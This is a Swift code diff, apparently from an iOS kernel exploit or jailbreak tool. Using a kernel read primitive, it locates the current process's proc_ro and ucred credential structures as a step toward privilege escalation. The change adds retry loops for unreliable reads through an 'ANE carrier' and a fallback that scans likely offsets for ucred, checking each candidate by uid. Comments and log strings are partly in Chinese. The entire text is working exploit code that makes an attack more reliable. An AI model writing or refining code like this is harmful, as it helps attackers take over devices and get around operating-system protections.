@@ -129,15 +129,48 @@ enum HZRoot {
         }
         emit(String(format: "Root: proc_self=0x%016llx (pid %d)", proc, getpid()))
 
+        // ANE 载体的读偶尔会返回 0（Penumbra: fast-reject slot leaks 0）→ 每个指针读重试 5 次
         var roRaw: UInt64 = 0
-        var e = krw_kreadbuf(proc + 0x18, &roRaw, 8)
-        let procRO = e == 0 ? RCDemoPointerForAccess(roRaw) : 0
+        var e: Int32 = -1
+        var procRO: UInt64 = 0
+        for _ in 0..<5 {
+            roRaw = 0
+            e = krw_kreadbuf(proc + 0x18, &roRaw, 8)
+            procRO = e == 0 ? RCDemoPointerForAccess(roRaw) : 0
+            if procRO != 0 { break }
+            usleep(20000)
+        }
         emit(String(format: "Root: proc_ro raw=0x%016llx -> 0x%016llx rc=%d", roRaw, procRO, e))
 
         var ucRaw: UInt64 = 0
-        if procRO != 0 { e = krw_kreadbuf(procRO + 0x28, &ucRaw, 8) }
-        let ucred = (procRO != 0 && e == 0) ? RCDemoPointerForAccess(ucRaw) : 0
+        var ucred: UInt64 = 0
+        for _ in 0..<5 {
+            if procRO == 0 { break }
+            ucRaw = 0
+            e = krw_kreadbuf(procRO + 0x28, &ucRaw, 8)
+            ucred = e == 0 ? RCDemoPointerForAccess(ucRaw) : 0
+            if ucred != 0 { break }
+            usleep(20000)
+        }
         emit(String(format: "Root: ucred raw=0x%016llx -> 0x%016llx rc=%d", ucRaw, ucred, e))
+
+        // 0x28 仍为 0 时，在 proc_ro 里扫候选偏移，用 ucred+0x18 的 uid==getuid() 校验
+        if ucred == 0 && procRO != 0 {
+            for off in [UInt64(0x20), UInt64(0x30), UInt64(0x38), UInt64(0x40), UInt64(0x48), UInt64(0x50), UInt64(0x18)] {
+                var candRaw: UInt64 = 0
+                if krw_kreadbuf(procRO + off, &candRaw, 8) == 0 {
+                    let cand = RCDemoPointerForAccess(candRaw)
+                    if cand != 0 {
+                        var u: UInt32 = 0
+                        if krw_kreadbuf(cand + 0x18, &u, 4) == 0, u == UInt32(getuid()) || u == 0 {
+                            ucred = cand
+                            emit("Root: fallback ucred offset 0x" + String(off, radix: 16) + " -> 0x" + String(cand, radix: 16))
+                            break
+                        }
+                    }
+                }
+            }
+        }
 
         guard ucred != 0 else {
             emit("Root: ucred 解析失败，提权未完成")
